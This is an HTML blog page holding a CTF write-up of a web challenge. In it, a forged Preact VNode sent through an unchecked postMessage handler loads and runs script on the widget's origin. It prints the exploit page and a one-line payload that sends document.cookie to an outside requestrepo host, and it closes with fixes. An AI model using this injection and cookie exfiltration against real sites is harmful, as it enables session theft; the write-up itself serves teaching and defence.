@@ -1,0 +1,167 @@
+<!doctype html>
+<html lang="en">
+    <head>
+        <meta charset="utf-8" />
+        <meta name="viewport" content="width=device-width, initial-scale=1" />
+        <title>DeliverySupport — b0510</title>
+        <meta name="description" content="Srdnlen CTF Delivery Support write-up: postMessage origin confusion and Preact VNode injection." />
+        <link rel="icon" href="../../../public/favicon.ico" sizes="any" />
+        <link rel="icon" type="image/png" sizes="32x32" href="../../../public/favicon-32x32.png" />
+        <link rel="icon" type="image/png" sizes="16x16" href="../../../public/favicon-16x16.png" />
+        <link rel="apple-touch-icon" href="../../../public/apple-touch-icon.png" />
+        <link rel="manifest" href="../../../public/site.webmanifest" />
+        <link rel="preconnect" href="https://fonts.googleapis.com" />
+        <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+        <link href="https://fonts.googleapis.com/css2?family=Newsreader:ital,opsz,wght@0,6..72,300;0,6..72,400;1,6..72,300;1,6..72,400&amp;family=Berkeley+Mono&amp;display=swap" rel="stylesheet" />
+        <link rel="stylesheet" href="../../css/main.css" />
+        <script src="../../js/theme.js"></script>
+    </head>
+
+    <body>
+        <header>
+            <div class="header-inner">
+                <a href="../../../index.html" class="site-title">b0510</a>
+                <nav>
+                    <a href="../../../index.html#projects">projects</a>
+                    <a href="../../../index.html#contact">contact</a>
+                    <label class="theme-toggle" title="Toggle theme">
+                        <input type="checkbox" id="themeToggle" aria-label="Toggle dark mode" />
+                        <span class="track">
+                            <svg viewBox="0 0 24 24">
+                                <circle cx="12" cy="12" r="4" />
+                                <path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M4.93 19.07l1.41-1.41M17.66 6.34l1.41-1.41" />
+                            </svg>
+                            <svg viewBox="0 0 24 24">
+                                <path d="M21 12.79A9 9 0 1111.21 3 7 7 0 0021 12.79z" />
+                            </svg>
+                        </span>
+                        <span class="thumb"></span>
+                    </label>
+                </nav>
+            </div>
+        </header>
+
+        <div class="site-wrap">
+            <main>
+                <article class="writeup">
+                    <div class="intro">
+                        <h1>Delivery Support</h1>
+                    </div>
+
+                    <div class="writeup-meta">
+                        <p>&gt; <strong>CTF:</strong> Srdnlen CTF</p>
+                        <p>&gt; <strong>Category:</strong> Web</p>
+                        <p>&gt; <strong>Difficulty:</strong> Medium</p>
+                        <p>&gt; <strong>Solves:</strong> —</p>
+                    </div>
+
+                    <h2 class="section-title">Description</h2>
+                    <p>Porter Parcel's help center embeds a Preact chat widget as an iframe and sends it questions via <code>postMessage</code>. The admin bot stores the flag in a <code>flag</code> cookie on the app origin, so the goal is to run script inside the widget's origin.</p>
+                    <p><strong>Files provided:</strong> <code>index.html</code>, <code>widget.html</code>, <code>widget.js</code>, <code>site.js</code>, <code>site.css</code>, <code>home.css</code>, <code>widget.css</code></p>
+
+                    <h2 class="section-title">Approach</h2>
+                    <p>The intended message path is narrow: the FAQ page has one button, <code>site.js</code> posts a <strong>string</strong> to the widget iframe, and the widget renders it. The vulnerability is that the widget trusts this contract blindly — it does not validate the parent's origin, does not enforce that <code>content</code> is a string, and the widget page is framable by anyone.</p>
+                    <p>The chain worked as follows:</p>
+                    <ol>
+                        <li><strong>Arbitrary Framing:</strong> Nothing on <code>widget.html</code> sends <code>Content-Security-Policy: frame-ancestors</code> or <code>X-Frame-Options</code>, so an attacker page can frame it and become its parent. The widget's only check is <code>event.source !== parent</code>, which the attacker trivially satisfies by <em>being</em> the parent.</li>
+                        <li><strong>Non-String Content Injection:</strong> The legitimate sender (<code>site.js</code>) always sends a string. The attacker sends an object shaped like a Preact VNode with <code>type: "script"</code>. Preact cannot distinguish it from a real VNode, so it creates and executes a real <code>&lt;script&gt;</code> tag on the widget's origin.</li>
+                        <li><strong>Exfiltration:</strong> The injected script runs on the challenge origin, reads <code>document.cookie</code> (the flag) and beacons it to an attacker-controlled endpoint.</li>
+                        <li><strong>Bot visit:</strong> the attacker page is submitted to <code>/report/</code>; the bot opens it with the <code>flag</code> cookie attached to the app origin and stays for 15 seconds, enough for the beacon to arrive.</li>
+                    </ol>
+
+                    <h2 class="section-title">Technical Analysis</h2>
+                    <h3>The Legitimate Contract</h3>
+                    <p><code>site.js</code> is the only intended sender. The FAQ button carries a question string, and it posts it to the widget iframe:</p>
+                    <div class="terminal-block"><pre><code>document.querySelector('[data-ask]').addEventListener('click', event =&gt; {
+  chat.open = true;
+  frame.contentWindow.postMessage({
+    type: 'chat-message', content: event.currentTarget.dataset.ask
+  }, window.origin);
+});</code></pre></div>
+                    <ul>
+                        <li><strong>Assumption 1:</strong> the widget is only ever framed by <code>/index.html</code> (same origin).</li>
+                        <li><strong>Assumption 2:</strong> <code>content</code> is always a string, because the only sender sends one.</li>
+                        <li><strong>The FAQ hint:</strong> "Why does the support assistant return the same response?" hides an <code>Open the assistant</code> button with <code>data-ask="Why does the assistant repeat itself?"</code>, pointing at the static <code>replies</code> array and the message path.</li>
+                        <li><strong>Widget handshake:</strong> the widget posts <code>{ type: 'widget-ready' }</code> back to its parent, which is likewise never validated.</li>
+                    </ul>
+
+                    <h3>The Vulnerable Handler</h3>
+                    <div class="terminal-block"><pre><code>function receive(event) {
+  // no event.origin check
+  if (event.source !== parent) return;
+  // shape check only
+  if (event.data?.type === 'chat-message')
+    // content not coerced to string
+    addMessage(event.data.content);
+}</code></pre></div>
+                    <ul>
+                        <li><strong>Weak check:</strong> <code>event.source !== parent</code> accepts any page that frames the widget.</li>
+                        <li><strong>Sink:</strong> <code>addMessage(content)</code> stores the raw value; Preact 10.29.8 renders it with <code>h('p', { key: index, class: ... }, message.content)</code>. A string becomes a text child, an object is treated as a VNode.</li>
+                        <li><strong>Tooling Used:</strong> Browser DevTools, Preact source (VNode structure), requestrepo.com for hosting and exfiltration.</li>
+                    </ul>
+
+                    <h3>Execution Steps &amp; Payload Findings</h3>
+                    <p><strong>1. Framing &amp; Message Spray</strong></p>
+                    <p>The exploit page frames the widget and re-sends the payload every 500ms to win the race against iframe load and re-renders. In the local Compose setup nginx exposes everything on <code>127.0.0.1:80</code> (<code>/</code> to the app on 3001, <code>/report/</code> to the bot on 3000), so the iframe target is <code>http://127.0.0.1/widget.html</code>:</p>
+                    <div class="terminal-block"><pre><code>&lt;iframe src="http://127.0.0.1/widget.html" onload="send"&gt;&lt;/iframe&gt;
+
+&lt;script&gt;
+    setInterval(() =&gt; {
+        frames[0].postMessage({type: "chat-message", "content": {
+            constructor: void 0,
+            key: 10,
+            props: {"src": "https://xe1cnf17.requestrepo.com/a.js"},
+            ref: null,
+            type: "script",
+            __: null,
+            __b: 1,
+            __c: null,
+            __e: null,
+            __i: -1,
+            __k: null,
+            __u: 0,
+            __v: 14
+        }}, "*")
+    }, 500)
+&lt;/script&gt;</code></pre></div>
+                    <ul>
+                        <li><strong>Why the <code>__*</code> fields:</strong> they mimic Preact's internal VNode bookkeeping so the object survives reconciliation and is treated as an element, not text.</li>
+                        <li><strong>Why <code>constructor: void 0</code>:</strong> prevents the object from being classified as an ordinary JS object during Preact's type checks.</li>
+                        <li><strong>Why the interval:</strong> the widget may not have attached its listener yet on first send, and re-renders can drop the injected node; spraying makes the exploit reliable.</li>
+                        <li><strong>About <code>onload="send"</code>:</strong> a leftover from local testing — no <code>send</code> function exists, so the interval does all the work.</li>
+                    </ul>
+
+                    <p><strong>2. Script Execution on the Widget Origin</strong></p>
+                    <p>Preact renders the forged VNode into <code>&lt;script src="https://xe1cnf17.requestrepo.com/a.js"&gt;</code>, which the browser fetches and executes on the widget's origin (<code>127.0.0.1</code> locally, the challenge host in production).</p>
+
+                    <p><strong>3. Cookie Exfiltration</strong></p>
+                    <p>The hosted payload beacons the whole cookie jar to the requestrepo endpoint:</p>
+                    <div class="terminal-block"><pre><code>navigator.sendBeacon("https://xe1cnf17.requestrepo.com", document.cookie);</code></pre></div>
+
+                    <p><strong>4. Reporting the URL</strong></p>
+                    <p>The attacker page is posted to <code>/report/</code>. The bot accepts any <code>^https?://.*$</code> URL (limited to 2 submissions every 10 seconds), opens it with a <code>flag</code> cookie scoped to the app hostname (<code>Secure</code>, <code>SameSite=None</code>) and waits 15 seconds, so the beacon lands in the requestrepo log.</p>
+
+                    <h2 class="section-title">Root Cause &amp; Fix</h2>
+                    <ul>
+                        <li><strong>Framing:</strong> send <code>Content-Security-Policy: frame-ancestors 'self'</code> (or a specific origin) on <code>widget.html</code> so only the intended page can embed it.</li>
+                        <li><strong>Origin check:</strong> validate <code>event.origin</code> against the legitimate parent, not just <code>event.source</code>.</li>
+                        <li><strong>Type coercion:</strong> coerce incoming content with <code>String(content)</code> before storing it. Strings are always rendered as text; objects are interpreted as elements.</li>
+                        <li><strong>Schema whitelist:</strong> accept only <code>{ type: "chat-message", content: &lt;string&gt; }</code>.</li>
+                    </ul>
+
+                    <h2 class="section-title">Flag</h2>
+                    <div class="terminal-block"><pre><code>srdnlen{i_did_not_pwn_this_during_the_ctf_sadly}</code></pre></div>
+                </article>
+
+                <a class="back-link" href="../index.html">← back to articles</a>
+            </main>
+        </div>
+
+        <footer>
+            <div class="inner">
+                <p>&copy; 2026 Federico Bosio</p>
+                <a href="https://github.com/bosioF" target="_blank" rel="noopener noreferrer">github.com/bosioF</a>
+            </div>
+        </footer>
+    </body>
+</html>
